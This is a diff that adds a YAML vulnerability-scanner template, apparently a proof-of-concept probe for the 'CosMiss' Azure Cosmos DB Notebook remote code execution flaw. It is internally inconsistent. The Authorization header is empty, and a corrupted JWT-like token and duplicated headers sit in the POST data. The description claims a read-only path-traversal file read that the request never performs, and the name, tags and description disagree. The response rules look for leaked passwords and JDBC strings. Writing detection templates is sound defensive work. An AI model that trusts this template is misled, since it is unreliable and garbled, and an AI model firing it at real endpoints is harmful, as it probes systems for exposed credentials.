@@ -1,0 +1,91 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2110
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /api/controlplane/toolscontainer/cosmosaccounts/subscriptions/[tenant-id]/resourceGroups/Orca-Research/providers/Microsoft.DocumentDB/databaseAccounts/orca-cosmos-dev/containerconnections/multicontainer
+    Headers: |-
+      Authorization: Bearer
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      eyJ0eXAiOiJKV1QiLdaaaxxWMFRPSSIsImtpZCI6IjJaUXBKM1VwYmpBWVhZR2FYRUpsOGxWMFRPSSJ9.eyJhdWQddaaam5ldC8yMjdkY2ExZC1iMWE1LTQ0MDEtYTVmZi05N2Q5OTMxZWE4YmUvIiwiaWF0IjoxNjY0NzE4NTI3LCJuYmYiOjE2NjQ3MTg1MjcsImV4cCI6MTY2NDcyMzIxOSwiYWNyIjoiMSIsndkbkZ3d1lKQUNNNjJjdmkrbERTVnRpQWIvdEpDOW9HV2VFd2pwWGhsL2x3aStzVzZWWHB5UmV5ZFpwMVgiLCJhdI0N2QtOTc0ZTUzY2JkZjNjIiwiYXBwaWRhY3Icadasdddddab3NtbyIsIm9pZCI6IjNhMzJkNmU1LWEyYzMtNGM5MS1iOTA5LTc0N2YxNjQ2NDg3MSIsInB1aWQiOiIxMDAzMjAwMjM2RUJBODZEIiwicmgiOiIwLkFZSUFIY3A5SXFXeEFVU2xfNWZaa3g2b3ZrWklmM2tBdXRkUHVrUGF3ZmoyTUJPQ0FHay4iLCJzY3AiOiJ1c2VyX2ltcGVyc29uYXRpb24iLCJzdWIiOiJZTElsRzB1anZDaktlSWo5OHozRk94R3ZvTjl2Umx3UFRtczlOa1dfQng0IiwidGlkIjoiMjI3ZGNhMWQtYjFhNS00NDAxLWE1ZmYtOTdkOTkzMWVhOGJlIiwidW5pcXVlX25hbWUiOiJjb3Ntb0BvcmNhc2VjdXJpdHlyZXNlYXJjaC5vbm1pY3Jvc29mdC5jb20iLCJ1cG4iOiJjb3Ntb0BvcmNhc2VjdXJpdHlyZXNlYXJjaC5vbm1pY3Jvc29mdC5jb20iLCJ1dGkiOiJuZ3VDVm1qZFhrS3RUSW5BaG9GbEFBIiwidmVyIjoiMS4wIiwieG1zX3RjZHQiOjE2MTg4MTYwODl9.Gyd3LXwzBG1yj-JfO0PCXOyD0exC7U-MCXwJBdsadcadad3xLIRZ7NqBq5BhE0WXLV2cgziYf-CAT9QT6oy1yIn58RaRdMojlVbhCpxlfFTdnsOXiorzNwTHzcwwvWsM4fbl2vV-RKMO
+      Content-Type: application/json
+      Sec-Ch-Ua-Mobile: ?0
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/105.0.0.0 Safari/537.36
+      Sec-Ch-Ua-Platform: "macOS"
+      Accept: /
+      Origin: https://127.0.0.1
+      Sec-Fetch-Site: same-site
+      Sec-Fetch-Mode: cors
+      Sec-Fetch-Dest: empty
+      Referer: https://127.0.0.1/
+      Accept-Encoding: gzip, deflate
+      Accept-Language: en-IL,en;q=0.9,he-IL;q=0.8,he;q=0.7,en-US;q=0.6,pl;q=0.5
+
+      {"cosmosEndpoint":"https://127.0.0.1:443/","poolId":"default"}
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      jdbc:
+      password
+      hostname
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+  - path-traversal
+  - security-header
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CosMiss：Azure Cosmos DB Notebook 远程代码执行漏洞
+    Description: |-
+      枇杷五星加强版 黑伞安全 2023-06-13 18:51
+      路径穿越/文件读取读取特征文件（database），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: CosMiss：Azure Cosmos DB Notebook 远程代码执行漏洞
+  en:
+    Name: CosMissAzure Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (database); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: CosMissAzure
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
